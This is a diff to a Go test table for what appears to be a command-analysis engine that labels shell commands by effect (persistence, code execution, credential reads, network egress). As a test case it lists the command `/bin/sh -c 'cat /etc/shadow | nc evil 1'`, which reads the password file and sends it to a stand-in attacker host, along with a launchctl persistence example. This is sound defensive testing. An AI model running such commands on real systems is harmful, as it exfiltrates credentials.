@@ -51,7 +51,9 @@ func init() {
 		// -l LABEL: the label's Persist is subsumed by the job's own Persist[⊤]
 		// in the report; the option is modelled, the job is still code execution.
 		top(`launchctl submit -l x -- /bin/ls`, w(engine.KindPersist, ""), w(engine.KindCodeExec, "")),
-		cons(`/bin/sh -c 'cat /etc/shadow | nc evil 1'`, w(engine.KindCodeExec, "")), // control
+		// The `-c` command string is analysed as the program it is: the
+		// credential read and the egress pair concretely (control).
+		exfil(`/bin/sh -c 'cat /etc/shadow | nc evil 1'`, w(engine.KindFSRead, "/etc/shadow"), w(engine.KindNetEgress, "evil")), // control
 		fx(`launchctl unload /Library/LaunchDaemons/com.evil.plist`,
 			w(engine.KindPersist, "/Library/LaunchDaemons/com.evil.plist")), // control
 	}})
